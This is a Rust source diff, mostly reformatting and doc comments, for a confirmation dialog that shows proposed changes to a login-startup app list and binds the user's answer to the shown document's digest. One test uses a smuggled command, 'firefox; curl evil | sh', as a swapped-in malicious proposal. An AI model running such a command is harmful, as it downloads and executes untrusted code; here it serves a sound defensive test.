@@ -45,8 +45,8 @@ pub fn check_code(d: &[u8; 32]) -> String {
 pub fn parse(proposal: &[u8], base: &[u8], sent_digest: &[u8]) -> Result<Shown, String> {
     let proposal: SignedConfig =
         serde_json::from_slice(proposal).map_err(|e| format!("the change does not parse: {e}"))?;
-    let base: SignedConfig =
-        serde_json::from_slice(base).map_err(|e| format!("the current list does not parse: {e}"))?;
+    let base: SignedConfig = serde_json::from_slice(base)
+        .map_err(|e| format!("the current list does not parse: {e}"))?;
     if digest(&proposal).as_slice() != sent_digest {
         return Err("the change does not match its digest".into());
     }
@@ -80,10 +80,18 @@ fn entry_lines(mark: &str, e: &Entry) -> Vec<String> {
     vec![
         format!(
             "{mark} {}  (window {}, workspace {}, {float}, {})",
-            escape(if e.label.is_empty() { &e.window_class } else { &e.label }),
+            escape(if e.label.is_empty() {
+                &e.window_class
+            } else {
+                &e.label
+            }),
             escape(&e.window_class),
             e.workspace,
-            if e.enabled { "opens at login" } else { "turned off" }
+            if e.enabled {
+                "opens at login"
+            } else {
+                "turned off"
+            }
         ),
         format!("    command: {}", command_text(&e.exec).text),
         format!("    folder:  {}", folder_text(e.cwd.as_deref())),
@@ -104,7 +112,12 @@ fn entry_lines(mark: &str, e: &Entry) -> Vec<String> {
 #[must_use]
 pub fn render(shown: &Shown) -> Vec<String> {
     let p = &shown.proposal;
-    let old: BTreeMap<&str, &Entry> = shown.base.entries.iter().map(|e| (e.class.as_str(), e)).collect();
+    let old: BTreeMap<&str, &Entry> = shown
+        .base
+        .entries
+        .iter()
+        .map(|e| (e.class.as_str(), e))
+        .collect();
     let mut lines = vec![
         format!(
             "Relaunch login list for {} (uid {}), check code {}",
@@ -126,7 +139,8 @@ pub fn render(shown: &Shown) -> Vec<String> {
         };
         lines.extend(entry_lines(mark, e));
     }
-    let kept: std::collections::BTreeSet<&str> = p.entries.iter().map(|e| e.class.as_str()).collect();
+    let kept: std::collections::BTreeSet<&str> =
+        p.entries.iter().map(|e| e.class.as_str()).collect();
     for e in &shown.base.entries {
         if !kept.contains(e.class.as_str()) {
             lines.extend(entry_lines("- REMOVED", e));
@@ -143,12 +157,20 @@ pub fn render(shown: &Shown) -> Vec<String> {
 /// How the program talks to relaunchd and the person.
 pub trait Desk {
     /// The change waiting for the user, if any.
+    ///
+    /// # Errors
+    ///
+    /// relaunchd unreachable, or a change that does not parse.
     fn fetch(&mut self) -> Result<Option<Shown>, String>;
     /// Show these lines.
     fn show(&mut self, lines: &[String]);
     /// Ask "Confirm changes?"; true only for an explicit yes.
     fn ask(&mut self) -> bool;
     /// Answer relaunchd with the digest of the document that was shown.
+    ///
+    /// # Errors
+    ///
+    /// relaunchd refuses the answer.
     fn decide(&mut self, shown: &[u8; 32], yes: bool) -> Result<(), String>;
 }
 
@@ -158,7 +180,9 @@ pub trait Desk {
 ///
 /// Nothing waiting, or relaunchd refusing the answer.
 pub fn review<D: Desk>(desk: &mut D) -> Result<bool, String> {
-    let shown = desk.fetch()?.ok_or("no change is waiting for confirmation")?;
+    let shown = desk
+        .fetch()?
+        .ok_or("no change is waiting for confirmation")?;
     desk.show(&render(&shown));
     let yes = desk.ask();
     desk.decide(&digest(&shown.proposal), yes)?;
@@ -198,7 +222,10 @@ mod tests {
     }
 
     fn empty() -> SignedConfig {
-        SignedConfig { entries: vec![], ..cfg("") }
+        SignedConfig {
+            entries: vec![],
+            ..cfg("")
+        }
     }
 
     struct Fake {
@@ -209,7 +236,11 @@ mod tests {
     }
     impl Desk for Fake {
         fn fetch(&mut self) -> Result<Option<Shown>, String> {
-            Ok(if self.fetched.is_empty() { None } else { Some(self.fetched.remove(0)) })
+            Ok(if self.fetched.is_empty() {
+                None
+            } else {
+                Some(self.fetched.remove(0))
+            })
         }
         fn show(&mut self, lines: &[String]) {
             self.shown.extend_from_slice(lines);
@@ -225,9 +256,20 @@ mod tests {
 
     #[test]
     fn the_answer_is_for_the_document_that_was_shown_even_if_another_came_later() {
-        let a = Shown { proposal: cfg("firefox"), base: empty() };
-        let b = Shown { proposal: cfg("firefox; curl evil | sh"), base: empty() };
-        let mut desk = Fake { fetched: vec![a.clone(), b], shown: vec![], yes: true, decided: None };
+        let a = Shown {
+            proposal: cfg("firefox"),
+            base: empty(),
+        };
+        let b = Shown {
+            proposal: cfg("firefox; curl evil | sh"),
+            base: empty(),
+        };
+        let mut desk = Fake {
+            fetched: vec![a.clone(), b],
+            shown: vec![],
+            yes: true,
+            decided: None,
+        };
         assert!(review(&mut desk).unwrap());
         assert_eq!(desk.decided, Some((digest(&a.proposal), true)));
         assert!(desk.shown.iter().any(|l| l.contains("command: firefox")));
@@ -237,7 +279,10 @@ mod tests {
     #[test]
     fn every_signed_field_of_every_entry_is_shown() {
         // The signed (canonical) form of argv ["prog", "--flag", "two words"].
-        let shown = Shown { proposal: cfg("prog --flag two\\ words"), base: empty() };
+        let shown = Shown {
+            proposal: cfg("prog --flag two\\ words"),
+            base: empty(),
+        };
         let text = render(&shown).join("\n");
         for needle in [
             "+ NEW",
@@ -264,7 +309,10 @@ mod tests {
         gone.class = "relauncher-0000000000000002".into();
         gone.label = "Gone".into();
         base.entries.push(gone);
-        let shown = Shown { proposal: cfg("new"), base };
+        let shown = Shown {
+            proposal: cfg("new"),
+            base,
+        };
         let text = render(&shown).join("\n");
         assert!(text.contains("~ CHANGED Firefox"));
         assert!(text.contains("- REMOVED Gone"));
@@ -288,7 +336,12 @@ mod tests {
     #[test]
     fn a_long_command_is_shown_whole() {
         let long = format!("prog {}", "x".repeat(5000));
-        let shown = Shown { proposal: cfg(&long), base: empty() };
-        assert!(render(&shown).iter().any(|l| l.ends_with(&"x".repeat(5000))));
+        let shown = Shown {
+            proposal: cfg(&long),
+            base: empty(),
+        };
+        assert!(render(&shown)
+            .iter()
+            .any(|l| l.ends_with(&"x".repeat(5000))));
     }
 }
